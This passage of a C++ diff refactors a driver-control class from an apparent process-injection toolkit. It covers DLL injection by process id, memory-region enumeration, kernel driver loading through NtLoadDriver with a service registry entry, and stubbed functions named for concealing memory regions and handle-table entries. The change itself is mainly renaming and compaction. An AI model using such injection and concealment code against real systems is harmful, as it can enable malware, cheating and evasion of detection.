-    if (status == static_cast<NTSTATUS>(0xE01AF119) || NT_SUCCESS( status ))
+    if (st == 0xE01AF119u || NT_SUCCESS( static_cast<NTSTATUS>(st) ))
         return STATUS_SUCCESS;
-
-    return status;
+    return static_cast<NTSTATUS>(st);
 }
 
 NTSTATUS DriverControl::MmapDll( DWORD pid, const std::wstring& path, KMmapFlags, uint32_t, const std::wstring& )
@@ -364,69 +457,43 @@ NTSTATUS DriverControl::MmapDll( DWORD pid, const std::wstring& path, KMmapFlags
     return InjectDll( pid, path, IT_Thread );
 }
 
-NTSTATUS DriverControl::MmapDll( DWORD pid, void*, uint32_t, bool, KMmapFlags flags, uint32_t initRVA, const std::wstring& initArg )
-{
-    // address-based mapping: requires a path; Xenos uses the path overload for kernel modes
-    (void)pid; (void)flags; (void)initRVA; (void)initArg;
-    return STATUS_NOT_IMPLEMENTED;
-}
-
-NTSTATUS DriverControl::MMapDriver( const std::wstring& )
-{
-    return STATUS_NOT_IMPLEMENTED;
-}
-
-NTSTATUS DriverControl::ConcealVAD( DWORD, ptr_t, uint32_t )
-{
-    return STATUS_SUCCESS;
-}
-
-NTSTATUS DriverControl::UnlinkHandleTable( DWORD )
-{
-    return STATUS_SUCCESS;
-}
+NTSTATUS DriverControl::MmapDll( DWORD, void*, uint32_t, bool, KMmapFlags, uint32_t, const std::wstring& ) { return STATUS_NOT_IMPLEMENTED; }
+NTSTATUS DriverControl::MMapDriver( const std::wstring& ) { return STATUS_NOT_IMPLEMENTED; }
+NTSTATUS DriverControl::ConcealVAD( DWORD, ptr_t, uint32_t ) { return STATUS_SUCCESS; }
+NTSTATUS DriverControl::UnlinkHandleTable( DWORD ) { return STATUS_SUCCESS; }
 
 NTSTATUS DriverControl::EnumMemoryRegions( DWORD pid, std::vector<MEMORY_BASIC_INFORMATION64>& regions )
 {
-    HANDLE process = GetTargetHandle( pid );
-    if (!process)
-        return STATUS_INVALID_HANDLE;
-
+    HANDLE p = GetTargetHandle( pid );
+    if (!p) return STATUS_INVALID_HANDLE;
     regions.clear();
     MEMORY_BASIC_INFORMATION mbi = { 0 };
-    ptr_t address = 0;
-
-    while (VirtualQueryEx( process, reinterpret_cast<LPCVOID>(address), &mbi, sizeof( mbi ) ) == sizeof( mbi ))
+    ptr_t a = 0;
+    while (VirtualQueryEx( p, reinterpret_cast<LPCVOID>(a), &mbi, sizeof( mbi ) ) == sizeof( mbi ))
     {
-        MEMORY_BASIC_INFORMATION64 entry = { 0 };
-        entry.AllocationBase = reinterpret_cast<ULONGLONG>(mbi.AllocationBase);
-        entry.AllocationProtect = mbi.AllocationProtect;
-        entry.BaseAddress = reinterpret_cast<ULONGLONG>(mbi.BaseAddress);
-        entry.Protect = mbi.Protect;
-        entry.RegionSize = mbi.RegionSize;
-        entry.State = mbi.State;
-        entry.Type = mbi.Type;
-        regions.push_back( entry );
-
-        ptr_t next = reinterpret_cast<ptr_t>(mbi.BaseAddress) + mbi.RegionSize;
-        if (next <= address)
-            break;
-        address = next;
+        MEMORY_BASIC_INFORMATION64 e = { 0 };
+        e.AllocationBase = reinterpret_cast<ULONGLONG>(mbi.AllocationBase);
+        e.AllocationProtect = mbi.AllocationProtect;
+        e.BaseAddress = reinterpret_cast<ULONGLONG>(mbi.BaseAddress);
+        e.Protect = mbi.Protect;
+        e.RegionSize = mbi.RegionSize;
+        e.State = mbi.State;
+        e.Type = mbi.Type;
+        regions.push_back( e );
+        ptr_t n = reinterpret_cast<ptr_t>(mbi.BaseAddress) + mbi.RegionSize;
+        if (n <= a) break;
+        a = n;
     }
-
     return STATUS_SUCCESS;
 }
 
 NTSTATUS DriverControl::LoadDriver( const std::wstring& svcName, const std::wstring& path )
 {
     UNICODE_STRING Ustr;
-
     if (!path.empty() && PrepareDriverRegEntry( svcName, path ) != 0)
         return LastNtStatus();
-
     std::wstring regPath = L"\\registry\\machine\\SYSTEM\\CurrentControlSet\\Services\\" + svcName;
     SAFE_CALL( RtlInitUnicodeString, &Ustr, regPath.c_str() );
-
     return SAFE_NATIVE_CALL( NtLoadDriver, &Ustr );
 }
 
@@ -435,37 +502,24 @@ NTSTATUS DriverControl::UnloadDriver( const std::wstring& svcName )
     UNICODE_STRING Ustr = { 0 };
     std::wstring regPath = L"\\registry\\machine\\SYSTEM\\CurrentControlSet\\Services\\" + svcName;
     SAFE_CALL( RtlInitUnicodeString, &Ustr, regPath.c_str() );
-
-    NTSTATUS status = SAFE_NATIVE_CALL( NtUnloadDriver, &Ustr );
+    NTSTATUS st = SAFE_NATIVE_CALL( NtUnloadDriver, &Ustr );
     SHDeleteKeyW( HKEY_LOCAL_MACHINE, (L"SYSTEM\\CurrentControlSet\\Services\\" + svcName).c_str() );
-    return status;
+    return st;
 }
 
 LSTATUS DriverControl::PrepareDriverRegEntry( const std::wstring& svcName, const std::wstring& path )
 {
-    RegHandle svcRoot, svcKey;
-    DWORD dwType = 1;
-    LSTATUS status = 0;
-    WCHAR wszLocalPath[MAX_PATH] = { 0 };
-
-    swprintf_s( wszLocalPath, ARRAYSIZE( wszLocalPath ), L"\\??\\%s", path.c_str() );
-
-    status = RegOpenKeyW( HKEY_LOCAL_MACHINE, L"system\\CurrentControlSet\\Services", &svcRoot );
-    if (status)
-        return status;
-
-    status = RegCreateKeyW( svcRoot, svcName.c_str(), &svcKey );
-    if (status)
-        return status;
-
-    status = RegSetValueExW( svcKey, L"ImagePath", 0, REG_SZ,
-        reinterpret_cast<const BYTE*>(wszLocalPath),
-        static_cast<DWORD>(sizeof( WCHAR ) * (wcslen( wszLocalPath ) + 1)) );
-
-    if (status)
-        return status;
-
-    return RegSetValueExW( svcKey, L"Type", 0, REG_DWORD, reinterpret_cast<const BYTE*>(&dwType), sizeof( dwType ) );
+    RegHandle root, key;
+    DWORD type = 1;
+    WCHAR img[MAX_PATH] = { 0 };
+    swprintf_s( img, ARRAYSIZE( img ), L"\\??\\%s", path.c_str() );
+    LSTATUS st = RegOpenKeyW( HKEY_LOCAL_MACHINE, L"system\\CurrentControlSet\\Services", &root );
+    if (st) return st;
+    st = RegCreateKeyW( root, svcName.c_str(), &key );
+    if (st) return st;
+    st = RegSetValueExW( key, L"ImagePath", 0, REG_SZ, reinterpret_cast<const BYTE*>(img), static_cast<DWORD>(sizeof( WCHAR ) * (wcslen( img ) + 1)) );
+    if (st) return st;
+    return RegSetValueExW( key, L"Type", 0, REG_DWORD, reinterpret_cast<const BYTE*>(&type), sizeof( type ) );
 }
 
 }
